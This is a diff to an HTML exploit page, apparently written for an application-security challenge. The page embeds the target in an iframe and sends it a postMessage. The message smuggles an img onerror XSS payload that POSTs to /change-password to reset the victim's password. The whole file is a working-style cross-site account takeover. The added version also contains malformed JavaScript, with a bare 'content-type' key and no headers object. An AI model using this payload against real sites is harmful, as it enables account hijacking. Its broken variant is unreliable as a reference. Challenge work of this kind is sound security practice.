@@ -1,13 +1,13 @@
 <html>
-<body>
-<iframe id="f" src="https://fjeoqnzq.challenge.appsecmaster.net/"></iframe>
-<script>
-  document.getElementById('f').onload = function () {
-    document.getElementById('f').contentWindow.postMessage({
+  <body>
+  <iframe id="iframe"src="https://9mxofrtl.challenge.appsecmaster.net/"></iframe>
+  <script>
+  document.getElementById('iframe').onload = function() {
+    document.getElementById('iframe').contentWindow.postMessage({
       type: 'alert',
-      content: '<img src=x onerror="fetch(\'/change-password\',{method:\'POST\',headers:{\'Content-Type\':\'application/x-www-form-urlencoded\'},body:\'new_password=hacked123\'})">'
+      message: '<img src=x onerror="fetch(\'/change-password\', {method: \'POST\', content-type: \'application/x-www-form-urlencoded\', body: \'password=12345\'})">'
     }, '*');
-  };
-</script>
-</body>
+   };
+  </script>
+  </body>
 </html>
